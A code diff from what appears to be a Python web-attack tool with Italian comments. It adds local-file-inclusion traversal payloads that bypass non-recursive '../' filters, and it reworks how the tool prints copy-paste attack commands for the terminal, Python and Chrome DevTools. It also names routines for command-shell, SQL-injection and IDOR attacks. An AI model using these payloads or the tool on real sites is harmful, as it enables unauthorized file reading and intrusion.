@@ -665,6 +665,8 @@ def attack_lfi(start, inv, got):
                 cands = [("../" * depth) + tail]
                 if depth:
                     cands.append((".../" * depth) + tail)   # bypass se filtra '../' una volta
+                    cands.append(("..././" * depth) + tail)  # bypass str_replace('../','./') non ricorsivo
+                    cands.append(("....//" * depth) + tail)  # bypass str_replace('../','') non ricorsivo
                 if f.startswith("/") and depth == 0:
                     cands.append(f)                  # anche assoluto
                 if ext:
@@ -2785,6 +2787,14 @@ def _box(title, sub=""):
     print("=" * 56)
 
 
+def _div(label=""):
+    """Divisorio leggero per separare blocchi e comandi nel TUI (ASCII-safe)."""
+    if label:
+        print("  " + f"--- {label} ".ljust(54, "-"))
+    else:
+        print("  " + "-" * 54)
+
+
 def _hint(*msgs):
     """Righe-suggerimento guidate, visibili in qualsiasi terminale (ASCII)."""
     for m in msgs:
@@ -3580,9 +3590,11 @@ def _deep_analysis(start, pages, inv, got):
     if sects:
         print("\n  [2] COMANDI PRONTI (copia-incolla, gia' compilati — niente da sostituire):")
         for header, lines in sects:
-            print(f"\n   # {header}")
+            print()
+            _div(header)
             for ln in lines:
                 print(ln)
+        print()
     print()
     for _active in (attack_cmd_shell, attack_secret_use, attack_idor_param,
                     lambda s, i, g: attack_register_sqli(i, g),
@@ -3896,29 +3908,40 @@ def _short_cmd(cmd):
 
 def _print_alt(i, a):
     """Passi dell'alternativa scelta: Terminale e Chrome DevTools, pronti da incollare."""
-    print(f"\n--- {i}) {a['t']} ---")
+    print(f"\n=== {i}) {a['t']} ===")
     if a.get("steps"):
-        print("  RICETTA GUIDATA (passo-passo):")
+        print("\n  RICETTA GUIDATA (passo-passo):")
         k = 0
         for s in a["steps"]:
             if s.startswith("  "):
                 print(f"       {s.strip()}")
             else:
                 k += 1
-                print(f"    {k}. {s}")
+                print(f"\n    {k}. {s}")
         if not (a.get("term") or a.get("py") or a.get("chrome")):
+            print()
             return
-    print("  TERMINALE (copia-incolla):")
-    for s in a["term"]:
-        pre = "$ " if (s.split() or [""])[0] in _CMD0 else "  "
-        print(f"    {pre}{s}")
+    if a.get("term"):
+        print()
+        _div("TERMINALE (copia-incolla)")
+        first = True
+        for s in a["term"]:
+            cmd = (s.split() or [""])[0] in _CMD0
+            if cmd and not first:
+                print()                       # riga vuota tra un comando e il successivo
+            print(f"    {'$ ' if cmd else '  '}{s}")
+            first = False
     if a.get("py"):
-        print("  PYTHON (urllib, pronto da incollare/consegnare):")
+        print()
+        _div("PYTHON (urllib, pronto da consegnare)")
         for s in a["py"]:
             print(f"    | {s}")
-    print("  CHROME DevTools (F12 - Console / Elements / Network, copia-incolla):")
-    for s in a["chrome"]:
-        print(f"    > {s}")
+    if a.get("chrome"):
+        print()
+        _div("CHROME DevTools (F12: Console / Elements / Network)")
+        for s in a["chrome"]:
+            print(f"    > {s}")
+    print()
 
 
 def t_auto(url=None, src=None):
